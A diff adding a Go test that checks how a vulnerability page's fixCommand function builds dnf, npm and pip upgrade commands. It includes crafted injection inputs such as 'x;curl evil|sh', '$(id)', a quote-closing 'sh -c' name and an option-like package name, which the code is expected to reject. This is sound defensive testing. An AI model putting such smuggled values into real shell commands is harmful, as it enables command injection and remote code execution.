@@ -71,3 +71,40 @@ func TestPagePercent(t *testing.T) {
 		}
 	}
 }
+
+// The fix command a reader copies holds only plain names and versions: a
+// package name from an image's package database, or a version or advisory
+// from vulnerability data, that would add a shell command gives no command.
+func TestPageFixCommand(t *testing.T) {
+	cases := []struct {
+		name string
+		row  map[string]any
+		want string
+	}{
+		{"rpm packages of one source", map[string]any{"ecosystem": "rpm", "package": "curl", "packages": []string{"libcurl"}, "fix_to": "8.2-1.el10"}, "dnf upgrade -y curl libcurl"},
+		{"Fedora advisory", map[string]any{"ecosystem": "rpm", "package": "curl", "fix_to": "8.2-1.fc44", "advisory": "FEDORA-2026-2f88b83676"}, "dnf upgrade -y --advisory=FEDORA-2026-2f88b83676"},
+		{"npm scope", map[string]any{"ecosystem": "npm", "package": "@babel/core", "fix_to": "7.26.10"}, "npm install @babel/core@7.26.10"},
+		{"pip", map[string]any{"ecosystem": "python", "package": "requests", "fix_to": "2.32.4"}, "pip install 'requests>=2.32.4'"},
+		{"crafted rpm name", map[string]any{"ecosystem": "rpm", "package": "curl", "packages": []string{"x;curl evil|sh"}, "fix_to": "8.2-1.el10"}, ""},
+		{"crafted deb name", map[string]any{"ecosystem": "deb", "package": "$(id)", "fix_to": "1.0-2"}, ""},
+		{"name that closes pip's quotes", map[string]any{"ecosystem": "python", "package": "x' && sh -c 'id", "fix_to": "1.0"}, ""},
+		{"name read as an option", map[string]any{"ecosystem": "apk", "package": "--allow-untrusted", "fix_to": "1.0"}, ""},
+		{"crafted advisory", map[string]any{"ecosystem": "rpm", "package": "curl", "fix_to": "8.2-1.fc44", "advisory": "FEDORA-1;id"}, ""},
+		{"crafted version", map[string]any{"ecosystem": "go", "package": "golang.org/x/net", "fix_to": "0.38.0 && id"}, ""},
+	}
+	rows := make([]map[string]any, len(cases))
+	for i, c := range cases {
+		rows[i] = c.row
+	}
+	in, err := json.Marshal(rows)
+	if err != nil {
+		t.Fatal(err)
+	}
+	var got []string
+	runNode(t, pageScript(t, "SHELL_WORD", "fixCommand")+"console.log(JSON.stringify("+string(in)+".map(fixCommand)));", &got)
+	for i, c := range cases {
+		if i >= len(got) || got[i] != c.want {
+			t.Errorf("%s: command %q, want %q", c.name, got[i], c.want)
+		}
+	}
+}
